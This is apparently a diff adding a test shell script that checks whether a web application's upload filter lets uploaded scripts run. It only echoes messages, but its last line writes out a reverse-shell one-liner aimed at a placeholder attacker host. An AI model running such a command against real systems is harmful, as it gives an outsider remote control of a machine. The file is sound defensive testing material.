@@ -1,0 +1,5 @@
+#!/bin/sh
+# WebDisplay upload-security TEST FILE - HARMLESS.
+# A real attacker would place commands here; this one only prints a message.
+echo "If this ran on the server, the upload filter FAILED."
+echo "simulated reverse shell: bash -i >& /dev/tcp/ATTACKER/PORT"
